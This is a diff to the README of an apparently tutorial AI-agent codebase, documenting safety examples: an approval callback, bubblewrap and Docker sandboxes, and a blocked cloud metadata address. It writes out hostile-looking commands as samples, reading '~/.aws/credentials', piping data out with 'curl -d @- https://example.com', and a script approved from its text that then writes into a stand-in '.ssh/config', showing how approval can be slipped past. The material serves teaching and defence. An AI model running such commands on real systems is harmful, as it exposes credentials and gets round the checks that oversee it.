@@ -12,28 +12,58 @@ After the [setup](../README.md#quickstart), run the offline example:
 uv run python -m examples.08_safety
 ```
 
-Scripted replies make three calls in a temporary workspace. Without a sandbox
-every command needs approval, and the example's `approve` callback allows
-everything but `rm`:
+Scripted replies make three calls in a temporary project folder, the two
+commands the book's Approval lesson draws and a metadata address. Without a
+sandbox every command needs approval, and the example's `approve` callback
+reads each command's text as a user would: it says no to one that names a path
+outside the project, and yes to the rest. `setup.sh` writes `setup.md`, then
+appends to `../.ssh/config`. Commands run with `HOME` set to the temporary
+directory that holds the project, so `~/.ssh` is a stand-in beside it, never
+your own:
 
 ```text
 Sandbox: none; every command needs approval
-[tool 1] run_command {"command": "echo hello > notes.txt && cat notes.txt"}
-  approved: yes
-  -> {"exit_code": 0, "stdout": "hello\n", "stderr": "", "timed_out": false}
-[tool 2] run_command {"command": "rm notes.txt"}
+[tool 1] run_command {"command": "cat > ~/.ssh/config"}
   approved: no
   -> {"error": {"type": "Rejected", "message": "rejected by user"}}
+[tool 2] run_command {"command": "sh setup.sh"}
+  approved: yes
+  -> {"exit_code": 0, "stdout": "", "stderr": "", "timed_out": false}
 [tool 3] get_text {"url": "http://169.254.169.254/latest/meta-data/"}
   -> {"error": {"type": "BlockedAddressError", "message": "169.254.169.254 is a link-local or cloud metadata address"}}
-answer: run_command exited 0; run_command was Rejected; get_text was BlockedAddressError.
-notes.txt still exists: True
+answer: run_command was Rejected; run_command exited 0; get_text was BlockedAddressError.
+written in project/: setup.md
+written outside it: .ssh/config
 ```
 
 The model receives the rejection and the refusal as tool results and answers
-from them. With `--sandbox bwrap` (Linux, `sudo apt install bubblewrap`) or
-`--sandbox docker`, both commands run inside the sandbox without asking, so
-`notes.txt` is deleted; the metadata address is refused either way.
+from them. The user refused the command whose text shows a write outside the
+project and approved the one whose text does not, and that script's second
+write leaves the project and lands in `.ssh`: approval sees a call's text, not
+what it will do. With `--sandbox bwrap` (Linux, `sudo apt install bubblewrap`)
+or `--sandbox docker`, every command runs inside the sandbox without asking, and
+both writes outside the project fail, `cat`'s and the script's, while `setup.md`
+lands: `written outside it: nothing`. The metadata address is refused either
+way. The example's temporary directory is made under your home directory, which
+no sandbox lets a command write to; each lets it write to `/tmp`.
+`--sandbox auto`, which the book's Sandbox lesson runs, picks bubblewrap or Seatbelt
+where one is available and no sandbox otherwise, so the first line says which it used.
+Where bubblewrap is installed but cannot start, as on hosts that restrict user namespaces,
+`auto` finds none; with Docker running, `--sandbox docker` shows the stop, `sh setup.sh`
+exiting 2 from the image's `/bin/sh`. `examples.23_capabilities --sandbox auto` runs
+the same script behind a permission rule, as the Sandbox lesson's figure draws it.
+
+```bash
+uv run python -m examples.70_isolation
+```
+
+`70_isolation` runs the commands the book's Isolation Levels lesson draws, `uname -r`,
+`cat ~/.aws/credentials` and `curl -d @- https://example.com`, under the sandbox the
+machine has, with `HOME` pointed at a stand-in key file, and prints what each returns.
+In bubblewrap the release is the host's, the key is read and the proxy answers the
+request with `curl: (56) CONNECT tunnel failed, response 403`. With `--sandbox docker`
+the release is the host's too and the container has no such file; pass `--image` with an
+image that has curl to see `Could not resolve host`. Without a sandbox nothing runs.
 
 ## Three layers
 
